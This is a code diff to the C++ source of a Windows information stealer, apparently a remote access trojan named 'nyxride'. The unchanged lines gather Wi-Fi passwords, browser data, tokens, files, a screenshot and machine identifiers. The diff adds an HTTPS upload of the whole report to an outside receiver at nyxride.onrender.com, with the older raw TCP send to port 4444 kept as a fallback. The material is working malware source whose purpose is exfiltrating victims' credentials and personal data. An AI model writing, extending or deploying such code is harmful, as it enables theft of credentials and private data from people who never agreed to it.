@@ -16,6 +16,7 @@
 #include <iphlpapi.h>
 #include <algorithm>
 #include <cstdint>
+#include <cstdarg>
 #include <cstdio>
 #include <cstdlib>
 #include <cstring>
@@ -24,6 +25,8 @@
 
 namespace cfg {
 constexpr const char* kDefaultHost = "127.0.0.1";
+constexpr const char* kCloudHost = "nyxride.onrender.com";  // override: env RAT_CLOUD or argv[3]
+constexpr size_t kCloudPart = 4u << 20;
 constexpr uint16_t kDefaultPort = 4444;
 constexpr size_t kMaxFrame = 16u << 20, kChunk = 1u << 20, kMaxTargetFile = 4u << 20;
 constexpr size_t kMaxFiles = 400, kMaxTotalBytes = 64u << 20;
@@ -289,13 +292,46 @@ static bool exfil(const std::string& json,const std::string& host,uint16_t port)
     for(size_t off=0;ok&&off<json.size();off+=cfg::kChunk){ size_t n=std::min(cfg::kChunk,json.size()-off); std::vector<uint8_t> c; c.reserve(n+1); c.push_back((off+n<json.size())?1:0); c.insert(c.end(),json.begin()+off,json.begin()+off+n); ok=sendFrame(s,c); }
     if(ok){ std::vector<uint8_t> a; recvFrame(s,a); } closesocket(s); return ok; }
 
+static FILE* g_log=0;
+static void logf(const char* fmt,...){
+    va_list ap; va_start(ap,fmt); char buf[1024]; vsnprintf(buf,sizeof buf,fmt,ap); va_end(ap);
+    printf("%s\n",buf); fflush(stdout);
+    if(!g_log){ wchar_t tmp[MAX_PATH]; GetTempPathW(MAX_PATH,tmp); std::wstring p=std::wstring(tmp)+L"nyxride.log"; g_log=_wfopen(p.c_str(),L"a"); }
+    if(g_log){ fprintf(g_log,"%s\n",buf); fflush(g_log); }
+}
+
+// Uploads the report to the hosted receiver in 4 MiB parts. Mirror of cloud.py /api/drop.
+static bool httpsDrop(const std::string& json,const std::string& cloud){
+    std::wstring whost(cloud.begin(),cloud.end());
+    char session[48]; std::snprintf(session,sizeof session,"%08lx%04lx",(unsigned long)GetTickCount(),(unsigned long)GetCurrentProcessId());
+    const size_t kPart=cfg::kCloudPart; const size_t total=(json.size()+kPart-1)/kPart;
+    HINTERNET hs=WinHttpOpen(L"nyxride/3.0",WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,0,0,0); if(!hs){ logf("cloud: WinHttpOpen failed %lu",GetLastError()); return false; }
+    WinHttpSetTimeouts(hs,10000,10000,30000,30000);
+    HINTERNET hc=WinHttpConnect(hs,whost.c_str(),INTERNET_DEFAULT_HTTPS_PORT,0); if(!hc){ logf("cloud: connect %s failed %lu",cloud.c_str(),GetLastError()); WinHttpCloseHandle(hs); return false; }
+    bool ok=true; size_t sent=0;
+    for(size_t off=0;off<json.size();off+=kPart){
+        size_t n=std::min(kPart,json.size()-off); int last=(off+n>=json.size())?1:0; int seq=(int)(off/kPart);
+        wchar_t path[256]; swprintf(path,256,L"/api/drop?session=%hs&seq=%d&last=%d",session,seq,last);
+        HINTERNET hr=WinHttpOpenRequest(hc,L"POST",path,0,0,0,WINHTTP_FLAG_SECURE); bool partOk=false;
+        if(hr){ std::wstring hdr=L"Content-Type: application/octet-stream\r\n"; DWORD st=0,sl=sizeof st;
+            partOk=WinHttpSendRequest(hr,hdr.c_str(),(DWORD)hdr.size(),(LPVOID)(json.data()+off),(DWORD)n,(DWORD)n,0)&&WinHttpReceiveResponse(hr,0);
+            if(partOk&&WinHttpQueryHeaders(hr,WINHTTP_QUERY_STATUS_CODE|WINHTTP_QUERY_FLAG_NUMBER,0,&st,&sl,0)) partOk=(st==200);
+            WinHttpCloseHandle(hr); }
+        if(!partOk){ logf("cloud: part %d/%zu failed err=%lu",seq+1,total,GetLastError()); ok=false; break; }
+        sent+=n; logf("cloud: part %d/%zu ok (%zu bytes)",seq+1,total,n);
+    }
+    WinHttpCloseHandle(hc); WinHttpCloseHandle(hs); return ok&&sent==json.size();
+}
+
 int main(int argc,char** argv){
     g_app=envW(L"APPDATA"); g_local=envW(L"LOCALAPPDATA"); g_prof=envW(L"USERPROFILE"); g_prog=envW(L"PROGRAMDATA");
-    std::string host=cfg::kDefaultHost; uint16_t port=cfg::kDefaultPort;
+    std::string host=cfg::kDefaultHost; uint16_t port=cfg::kDefaultPort; std::string cloud=cfg::kCloudHost;
     if(const char* e=std::getenv("RAT_HOST")) if(*e) host=e; if(const char* e=std::getenv("RAT_PORT")){ int p=std::atoi(e); if(p>0&&p<65536) port=(uint16_t)p; }
-    if(argc>1&&argv[1][0]) host=argv[1]; if(argc>2){ int p=std::atoi(argv[2]); if(p>0&&p<65536) port=(uint16_t)p; }
-    WSADATA wsa{}; WSAStartup(MAKEWORD(2,2),&wsa); g_db.load();
-    std::string wifi; collectWifi(wifi); collectChromium(); collectFirefox(); collectTokens(); collectTargets(); std::string shot=screenshotB64();
+    if(const char* e=std::getenv("RAT_CLOUD")) if(*e) cloud=e;
+    if(argc>1&&argv[1][0]) host=argv[1]; if(argc>2){ int p=std::atoi(argv[2]); if(p>0&&p<65536) port=(uint16_t)p; } if(argc>3&&argv[3][0]) cloud=argv[3];
+    logf("nyxride start pid=%lu cloud=%s tcp=%s:%u",(unsigned long)GetCurrentProcessId(),cloud.c_str(),host.c_str(),(unsigned)port);
+    WSADATA wsa{}; WSAStartup(MAKEWORD(2,2),&wsa); g_db.load(); logf("sqlite dll: %s",g_db.ok?"ok":"missing");
+    std::string wifi; collectWifi(wifi); logf("wifi: %zu",wifi.empty()?0:1); collectChromium(); logf("chromium done"); collectFirefox(); collectTokens(); logf("tokens: %zu",g_tcount); collectTargets(); logf("files: %zu",g_fcount); std::string shot=screenshotB64(); logf("screenshot: %s",shot.empty()?"none":"ok");
     char hn[256]{}; DWORD hnz=sizeof hn; GetComputerNameA(hn,&hnz); wchar_t un[256]{}; DWORD unz=256; GetUserNameW(un,&unz);
     std::wstring cpu,guid; regStr(HKEY_LOCAL_MACHINE,L"HARDWARE\\DESCRIPTION\\System\\CentralProcessor\\0",L"ProcessorNameString",cpu); regStr(HKEY_LOCAL_MACHINE,L"SOFTWARE\\Microsoft\\Cryptography",L"MachineGuid",guid);
     MEMORYSTATUSEX ms{}; ms.dwLength=sizeof ms; GlobalMemoryStatusEx(&ms);
@@ -306,7 +342,10 @@ int main(int argc,char** argv){
     j+=",\"screen\":\""+std::to_string(GetSystemMetrics(SM_CXSCREEN))+"x"+std::to_string(GetSystemMetrics(SM_CYSCREEN))+"\",\"disks\":["+disks+"]}";
     j+=",\"wifi\":["+wifi+"],\"browsers\":["+g_browsers+"],\"tokens\":["+g_tokens+"],\"screenshot\":"; if(shot.empty()) j+="null"; else { j+="\""+shot+"\""; }
     j+=",\"files\":["+g_files+"]}";
-    bool sent=false; for(int i=0;i<5&&!sent;++i){ sent=exfil(j,host,port); if(!sent) Sleep(3000); }
+    logf("report size: %zu bytes",j.size());
+    bool sent=httpsDrop(j,cloud);
+    if(!sent){ logf("cloud failed, trying tcp %s:%u",host.c_str(),(unsigned)port); for(int i=0;i<3&&!sent;++i){ sent=exfil(j,host,port); if(!sent) Sleep(2000); } }
+    logf(sent?"done: report delivered":"FAILED: cloud and tcp both unreachable");
     WSACleanup(); return sent?0:1;
 }
 
